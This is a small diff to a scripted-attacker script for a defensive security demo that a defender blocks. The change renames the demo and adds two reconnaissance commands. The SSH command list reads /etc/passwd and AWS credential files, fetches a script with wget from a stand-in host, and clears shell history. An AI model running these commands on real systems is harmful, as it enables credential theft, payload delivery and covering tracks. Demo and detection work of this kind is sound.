@@ -1,4 +1,4 @@
-"""Scripted attacker for the Mirage demo. Runs the same story every time.
+"""Scripted attacker for the Off The Map demo. Runs the same story every time.
 
     docker compose --profile demo run --rm attacker            # waits for the defender to click Block
     docker compose --profile demo run --rm attacker --auto-block   # also clicks Block itself (CI / rehearsal)
@@ -123,7 +123,7 @@ def phase_ssh(creds):
         if len(lines) > 14:
             print(f"  ... ({len(lines) - 14} more lines)")
 
-    for cmd in ["whoami", "id", "uname -a", "cat /etc/passwd", "ls -la", "cat notes.txt",
+    for cmd in ["whoami", "id", "uname -a", "lsblk", "dpkg -l | grep -i mysql", "cat /etc/passwd", "ls -la", "cat notes.txt",
                 "grep -ri aws .", "ls -la", "cat .aws/credentials", "sudo -l", "wget http://203.0.113.66/x.sh",
                 "history -c", "exit"]:
         if cmd == "sudo -l":
